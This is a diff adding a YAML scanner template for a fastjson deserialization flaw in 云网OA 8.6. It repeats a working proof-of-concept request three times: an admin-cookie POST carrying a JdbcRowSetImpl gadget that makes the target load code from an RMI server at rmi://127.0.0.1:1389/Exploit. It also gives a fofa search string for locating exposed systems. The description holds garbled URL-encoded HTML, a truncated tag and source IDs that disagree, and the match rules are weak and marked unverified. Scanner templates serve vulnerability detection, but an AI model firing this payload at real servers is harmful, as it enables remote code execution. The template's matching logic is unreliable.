@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-5256'
+Name: '云网OA8.6存在fastjson反序列化漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/oa//setup/updateUiSetup'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Cookie: skincode=lte; name=admin; pwd=; JSESSIONID=85F37A117572BE90EA4BA0ED10F77EF5
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      uiSetup={"a":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl" }, "b":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"rmi://127.0.0.1:1389/Exploit", "autoCommit":true}}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      java.io
+      rmi://
+      ldap://
+      ClassicTransformer
+      Bindings
+      RMI
+      JNDI
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-502'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】云网OA8.6存在fastjson反序列化漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E云网OA8.6存在fastjson反序列化漏洞%3C/h2%3E
+  %3Cp%3E云网OA8.6使用fastjson1.2.37造成反序列化漏洞%3C/p%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E"云网OA"
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /oa//setup/updateUiSetup HTTP/1.1
+  Host: 192.168.0.7:8096
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Cookie: skincode=lte; name=admin; pwd=; JSESSIONID=85F37A117572BE90EA4BA0ED10F77EF5
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 196
+  uiSetup={"a":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl" }, "b":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"rmi://127.0.0.1:1389/Exploit", "autoCommit":true}}
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/773d195f-9171-4783-956b-4db556f93aae" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src=
+  
+  【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+  【语料来源】xsssql（xsssql/aid-8294）
+Solution: |-
+  禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108294
+  https://github.com/wy876/POC/assets/139549762/773d195f-9171-4783-956b-4db556f93aae
+  https://github.com/wy876/POC/assets/139549762/15be1a39-4102-4864-8cae-71e21e56187b
+  https://mp.weixin.qq.com/s/KNE7khKhG9-FLTJK73ZfNQ
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 云网OA8.6存在fastjson反序列化漏洞
+    Description: |
+      【语料描述】云网OA8.6存在fastjson反序列化漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E云网OA8.6存在fastjson反序列化漏洞%3C/h2%3E
+      %3Cp%3E云网OA8.6使用fastjson1.2.37造成反序列化漏洞%3C/p%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E"云网OA"
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /oa//setup/updateUiSetup HTTP/1.1
+      Host: 192.168.0.7:8096
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Cookie: skincode=lte; name=admin; pwd=; JSESSIONID=85F37A117572BE90EA4BA0ED10F77EF5
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 196
+      uiSetup={"a":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl" }, "b":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"rmi://127.0.0.1:1389/Exploit", "autoCommit":true}}
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/773d195f-9171-4783-956b-4db556f93aae" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src=
+      
+      【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+      【语料来源】xsssql（xsssql/aid-8294）
+    Solution: |
+      禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Insecure Deserialization (xsssql aid-8294)
+    Description: |
+      [Corpus] Insecure Deserialization in the component described by the article (aid-8294). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never deserialize untrusted data; upgrade affected libraries; apply class allowlisting and runtime protection.
+    AffectedProducts: ""
